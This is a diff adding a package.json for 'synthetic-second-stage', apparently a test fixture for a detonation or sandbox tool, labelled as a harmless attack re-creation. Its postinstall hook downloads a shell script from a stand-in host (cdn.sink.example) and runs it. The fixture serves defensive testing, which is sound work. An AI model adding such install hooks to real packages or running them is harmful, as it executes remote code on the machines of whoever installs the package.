@@ -1,0 +1,10 @@
+{
+  "name": "synthetic-second-stage",
+  "version": "1.0.1",
+  "description": "SYNTHETIC attack re-creation for Detonate (harmless): an install script downloads another script and runs it.",
+  "main": "index.js",
+  "license": "MIT",
+  "scripts": {
+    "postinstall": "curl -s -o /tmp/stage2.sh http://cdn.sink.example/stage2.sh && sh /tmp/stage2.sh"
+  }
+}
